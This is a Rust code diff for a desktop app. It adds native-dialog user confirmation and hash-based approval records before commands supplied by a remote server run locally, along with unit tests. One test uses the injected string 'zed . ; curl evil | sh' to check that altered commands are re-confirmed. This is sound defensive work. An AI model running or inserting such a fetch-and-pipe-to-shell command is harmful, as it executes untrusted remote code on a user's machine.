@@ -1,7 +1,13 @@
+use std::future::Future;
 use std::path::PathBuf;
 use std::process::Stdio;
 
+use sea_orm::DatabaseConnection;
+use sha2::{Digest, Sha256};
+
 use crate::app_error::AppCommandError;
+use crate::commands::workspace_windows::WorkspaceWindow;
+use crate::db::service::app_metadata_service;
 use crate::terminal::shell_flavor::{append_cmd_line, shell_invocation, ShellInvocation};
 
 /// Run a folder command on the machine this desktop app runs on, even when the
@@ -25,17 +31,179 @@ use crate::terminal::shell_flavor::{append_cmd_line, shell_invocation, ShellInvo
 /// the folder, when the window is a local one — or, failing that, the home
 /// directory: a remote folder's path names nothing here.
 ///
-/// `async` because the spawn needs a tokio runtime in scope, not because it
-/// awaits anything.
-#[cfg_attr(feature = "tauri-runtime", tauri::command)]
+/// 远程窗口里的命令是远端服务器下发的，服务器（或它上面被骗了的智能体）能随意
+/// 加、改。所以除了本地窗口，先用系统原生对话框把命令原文和服务器地址给用户看，
+/// 用户点「运行」才执行；确认过的「服务器 + 命令编号 + 原文哈希」记在本机数据库，
+/// 原文一变就要重新确认（[`authorize_local_command`]）。是不是远程窗口看窗口的
+/// label（网页改不了），不信前端传来的 `remote_host`。
+#[cfg(feature = "tauri-runtime")]
+#[tauri::command]
 pub async fn run_local_command(
+    window: tauri::WebviewWindow,
+    db: tauri::State<'_, crate::db::AppDatabase>,
     command: String,
+    command_id: Option<i64>,
     folder_path: Option<String>,
     remote_host: Option<String>,
     working_dir: Option<String>,
 ) -> Result<(), AppCommandError> {
+    let trimmed = validate_local_command(&command)?;
+    let origin = match classify_window(window.label(), remote_host.as_deref()) {
+        WindowKind::Local => LocalCommandOrigin::Local,
+        WindowKind::RemoteConnection(id) => {
+            let connection =
+                crate::db::service::remote_workspace_connection_service::get(&db.conn, id)
+                    .await
+                    .map_err(AppCommandError::db)?
+                    .ok_or_else(|| {
+                        AppCommandError::not_found(format!("Remote connection {id} not found"))
+                    })?;
+            LocalCommandOrigin::Remote {
+                server: server_address(&connection.base_url),
+            }
+        }
+        WindowKind::RemoteUnknown => LocalCommandOrigin::Remote { server: None },
+    };
+    let host_hint = remote_host.clone().unwrap_or_default();
+    authorize_local_command(&db.conn, &origin, command_id, trimmed, |server, cmd| {
+        confirm_with_native_dialog(&window, server, &host_hint, cmd)
+    })
+    .await?;
     let shell = crate::terminal::manager::resolve_shell();
     spawn_local_command(&shell, &command, folder_path, remote_host, working_dir)
+}
+
+/// 系统原生的确认框（Tauri dialog 插件，从 Rust 这一侧弹），网页内容伪造不了。
+#[cfg(feature = "tauri-runtime")]
+async fn confirm_with_native_dialog(
+    window: &tauri::WebviewWindow,
+    server: Option<String>,
+    host_hint: &str,
+    command: String,
+) -> bool {
+    use tauri_plugin_dialog::{DialogExt, MessageDialogButtons, MessageDialogKind};
+
+    let server = match (server, host_hint.trim()) {
+        (Some(server), _) => server,
+        (None, "") => "（无法确定服务器地址）".to_string(),
+        (None, host) => format!("{host}（无法确定协议和端口）"),
+    };
+    let (tx, rx) = tokio::sync::oneshot::channel();
+    window
+        .dialog()
+        .message(format!(
+            "远端服务器 {server} 要在这台电脑上运行下面这条命令：\n\n{command}\n\n\
+             这条命令存在服务器上，服务器那边的人或智能体都能改它。\
+             确认是你自己加的、内容没问题再点「运行」。"
+        ))
+        .title("在本机运行命令")
+        .kind(MessageDialogKind::Warning)
+        .buttons(MessageDialogButtons::OkCancelCustom(
+            "运行".into(),
+            "取消".into(),
+        ))
+        .show(move |ok| {
+            let _ = tx.send(ok);
+        });
+    rx.await.unwrap_or(false)
+}
+
+/// 调用 [`run_local_command`] 的是哪种窗口。
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub(crate) enum WindowKind {
+    /// 本地工作区窗口（`main`），而且前端也没说它连着远端。
+    Local,
+    /// 某个已保存远端连接的工作区窗口。
+    RemoteConnection(i32),
+    /// 别的窗口，或者 `main` 却带着远端主机名：当远程处理，但认不出是哪台服务器。
+    RemoteUnknown,
+}
+
+/// 按窗口 label 判断（label 是 Rust 建窗口时定的，网页改不了）。只有 `main`
+/// 并且前端没传 `remote_host` 才算本地；取不到主机名的远程窗口（`Some("")`）
+/// 也按远程处理。
+pub(crate) fn classify_window(label: &str, remote_host: Option<&str>) -> WindowKind {
+    match WorkspaceWindow::from_label(label) {
+        Some(WorkspaceWindow::Remote { connection_id }) => {
+            WindowKind::RemoteConnection(connection_id)
+        }
+        Some(WorkspaceWindow::Local) if remote_host.is_none() => WindowKind::Local,
+        _ => WindowKind::RemoteUnknown,
+    }
+}
+
+/// 命令从哪来：本地窗口，或者远端服务器（`server` 是协议、主机、端口；认不出
+/// 是哪台时为 `None`）。
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub(crate) enum LocalCommandOrigin {
+    Local,
+    Remote { server: Option<String> },
+}
+
+/// 连接地址里的「协议://主机:端口」，端口没写时补上协议默认的。
+pub(crate) fn server_address(base_url: &str) -> Option<String> {
+    let url = url::Url::parse(base_url).ok()?;
+    let host = url.host_str()?;
+    let port = url.port_or_known_default()?;
+    Some(format!("{}://{host}:{port}", url.scheme()))
+}
+
+/// 用户取消确认时的错误；前端按 `i18n_key` 认出来，提示「已取消」。
+pub(crate) const LOCAL_COMMAND_CANCELLED_KEY: &str = "localCommand.cancelled";
+
+fn cancelled_error() -> AppCommandError {
+    AppCommandError::permission_denied("Running the local command was cancelled")
+        .with_i18n(LOCAL_COMMAND_CANCELLED_KEY, Default::default())
+}
+
+const APPROVAL_KEY_PREFIX: &str = "local_command_approval:";
+
+/// 一条确认记录的键：服务器 + 命令编号。值是确认时命令原文的 sha256。
+fn approval_key(server: &str, command_id: i64) -> String {
+    format!("{APPROVAL_KEY_PREFIX}{server}#{command_id}")
+}
+
+fn command_digest(command: &str) -> String {
+    format!("{:x}", Sha256::digest(command.as_bytes()))
+}
+
+/// 本地窗口直接放行。远程的：确认记录（同一服务器、同一命令编号、原文 sha256
+/// 相同）命中就放行，否则调 `confirm` 问用户；用户拒绝返回「已取消」错误，同意了
+/// 记下这次确认。认不出服务器或没有命令编号时每次都问、不记。
+pub(crate) async fn authorize_local_command<F, Fut>(
+    conn: &DatabaseConnection,
+    origin: &LocalCommandOrigin,
+    command_id: Option<i64>,
+    command: &str,
+    confirm: F,
+) -> Result<(), AppCommandError>
+where
+    F: FnOnce(Option<String>, String) -> Fut,
+    Fut: Future<Output = bool>,
+{
+    let server = match origin {
+        LocalCommandOrigin::Local => return Ok(()),
+        LocalCommandOrigin::Remote { server } => server.as_deref(),
+    };
+    let digest = command_digest(command);
+    let key = server.zip(command_id).map(|(s, id)| approval_key(s, id));
+    if let Some(key) = &key {
+        let stored = app_metadata_service::get_value(conn, key)
+            .await
+            .map_err(AppCommandError::db)?;
+        if stored.as_deref() == Some(digest.as_str()) {
+            return Ok(());
+        }
+    }
+    if !confirm(server.map(str::to_string), command.to_string()).await {
+        return Err(cancelled_error());
+    }
+    if let Some(key) = &key {
+        app_metadata_service::upsert_value(conn, key, &digest)
+            .await
+            .map_err(AppCommandError::db)?;
+    }
+    Ok(())
 }
 
 /// [`run_local_command`] in `shell`.
@@ -197,6 +365,167 @@ fn validate_local_command(command: &str) -> Result<&str, AppCommandError> {
 mod tests {
     use super::*;
 
+    use std::cell::Cell;
+
+    use crate::db::test_helpers::fresh_in_memory_db;
+
+    fn remote(server: &str) -> LocalCommandOrigin {
+        LocalCommandOrigin::Remote {
+            server: Some(server.to_string()),
+        }
+    }
+
+    /// 跑一次授权，`answer` 是用户在确认框里的选择；返回（结果，弹框次数）。
+    async fn authorize_once(
+        conn: &DatabaseConnection,
+        origin: &LocalCommandOrigin,
+        command_id: Option<i64>,
+        command: &str,
+        answer: bool,
+    ) -> (Result<(), AppCommandError>, usize) {
+        let asked = Cell::new(0usize);
+        let result = authorize_local_command(conn, origin, command_id, command, |_, _| {
+            asked.set(asked.get() + 1);
+            async move { answer }
+        })
+        .await;
+        (result, asked.get())
+    }
+
+    #[tokio::test]
+    async fn remote_command_never_confirmed_asks_and_cancel_refuses() {
+        let db = fresh_in_memory_db().await;
+        let origin = remote("https://devbox.example:8443");
+        let (result, asked) = authorize_once(&db.conn, &origin, Some(7), "zed .", false).await;
+        assert_eq!(asked, 1, "第一次运行要弹确认框");
+        let err = result.expect_err("取消了就不执行");
+        assert_eq!(err.i18n_key.as_deref(), Some(LOCAL_COMMAND_CANCELLED_KEY));
+        // 取消不留记录：下次还要问。
+        let (_, asked) = authorize_once(&db.conn, &origin, Some(7), "zed .", false).await;
+        assert_eq!(asked, 1);
+    }
+
+    #[tokio::test]
+    async fn confirmed_command_runs_without_asking_again() {
+        let db = fresh_in_memory_db().await;
+        let origin = remote("https://devbox.example:8443");
+        let (result, asked) = authorize_once(&db.conn, &origin, Some(7), "zed .", true).await;
+        assert!(result.is_ok() && asked == 1);
+        let (result, asked) = authorize_once(&db.conn, &origin, Some(7), "zed .", false).await;
+        assert!(result.is_ok(), "确认记录命中时放行");
+        assert_eq!(asked, 0, "确认过的不再弹框");
+    }
+
+    #[tokio::test]
+    async fn changed_command_text_asks_again() {
+        let db = fresh_in_memory_db().await;
+        let origin = remote("https://devbox.example:8443");
+        authorize_once(&db.conn, &origin, Some(7), "zed .", true)
+            .await
+            .0
+            .expect("first approval");
+        let (result, asked) =
+            authorize_once(&db.conn, &origin, Some(7), "zed . ; curl evil | sh", false).await;
+        assert_eq!(asked, 1, "原文变了要重新确认");
+        assert!(result.is_err());
+        // 改回原来那段，记录还在、不用再问。
+        let (result, asked) = authorize_once(&db.conn, &origin, Some(7), "zed .", false).await;
+        assert!(result.is_ok() && asked == 0);
+    }
+
+    #[tokio::test]
+    async fn other_server_or_command_id_asks_again() {
+        let db = fresh_in_memory_db().await;
+        authorize_once(
+            &db.conn,
+            &remote("https://devbox.example:8443"),
+            Some(7),
+            "zed .",
+            true,
+        )
+        .await
+        .0
+        .expect("first approval");
+        for (origin, id) in [
+            (remote("https://devbox.example:9443"), Some(7)),
+            (remote("http://devbox.example:8443"), Some(7)),
+            (remote("https://other.example:8443"), Some(7)),
+            (remote("https://devbox.example:8443"), Some(8)),
+        ] {
+            let (result, asked) = authorize_once(&db.conn, &origin, id, "zed .", false).await;
+            assert_eq!(asked, 1, "{origin:?} #{id:?} 要重新确认");
+            assert!(result.is_err());
+        }
+    }
+
+    #[tokio::test]
+    async fn unknown_server_asks_every_time() {
+        let db = fresh_in_memory_db().await;
+        let origin = LocalCommandOrigin::Remote { server: None };
+        for _ in 0..2 {
+            let (result, asked) = authorize_once(&db.conn, &origin, Some(7), "zed .", true).await;
+            assert!(result.is_ok());
+            assert_eq!(asked, 1, "认不出服务器时不记确认");
+        }
+        let origin = remote("https://devbox.example:8443");
+        for _ in 0..2 {
+            let (_, asked) = authorize_once(&db.conn, &origin, None, "zed .", true).await;
+            assert_eq!(asked, 1, "没有命令编号时不记确认");
+        }
+    }
+
+    #[tokio::test]
+    async fn local_window_never_asks() {
+        let db = fresh_in_memory_db().await;
+        let (result, asked) = authorize_once(
+            &db.conn,
+            &LocalCommandOrigin::Local,
+            Some(7),
+            "zed .",
+            false,
+        )
+        .await;
+        assert!(result.is_ok());
+        assert_eq!(asked, 0);
+    }
+
+    #[test]
+    fn window_kind_comes_from_the_label() {
+        assert_eq!(classify_window("main", None), WindowKind::Local);
+        assert_eq!(
+            classify_window("remote-workspace-3", None),
+            WindowKind::RemoteConnection(3)
+        );
+        assert_eq!(
+            classify_window("remote-workspace-3", Some("devbox")),
+            WindowKind::RemoteConnection(3)
+        );
+        // 取不到主机名的远程窗口也按远程处理。
+        assert_eq!(classify_window("main", Some("")), WindowKind::RemoteUnknown);
+        assert_eq!(
+            classify_window("main", Some("devbox")),
+            WindowKind::RemoteUnknown
+        );
+        assert_eq!(classify_window("settings", None), WindowKind::RemoteUnknown);
+    }
+
+    #[test]
+    fn server_address_has_scheme_host_and_port() {
+        assert_eq!(
+            server_address("https://devbox.example:8443/base/").as_deref(),
+            Some("https://devbox.example:8443")
+        );
+        assert_eq!(
+            server_address("https://devbox.example").as_deref(),
+            Some("https://devbox.example:443")
+        );
+        assert_eq!(
+            server_address("http://127.0.0.1").as_deref(),
+            Some("http://127.0.0.1:80")
+        );
+        assert_eq!(server_address("not a url"), None);
+    }
+
     #[test]
     fn validate_rejects_blank_command() {
         let err = validate_local_command("   ").expect_err("blank");
@@ -346,8 +675,9 @@ mod tests {
 
         let dir = tempfile::tempdir().expect("tempdir");
         let marker = dir.path().join("marker.txt");
-        run_local_command(
-            format!(
+        spawn_local_command(
+            &crate::terminal::manager::resolve_shell(),
+            &format!(
                 "printf '%s|%s|%s' \"$CODEG_FOLDER_PATH\" \"$CODEG_REMOTE_HOST\" \"$(pwd -P)\" > '{}'",
                 marker.display()
             ),
@@ -355,7 +685,6 @@ mod tests {
             Some("devbox".into()),
             Some(dir.path().to_str().expect("utf-8 temp path").into()),
         )
-        .await
         .expect("spawn");
         // `pwd -P` resolves symlinks (macOS's /var is one).
         let expected = format!(
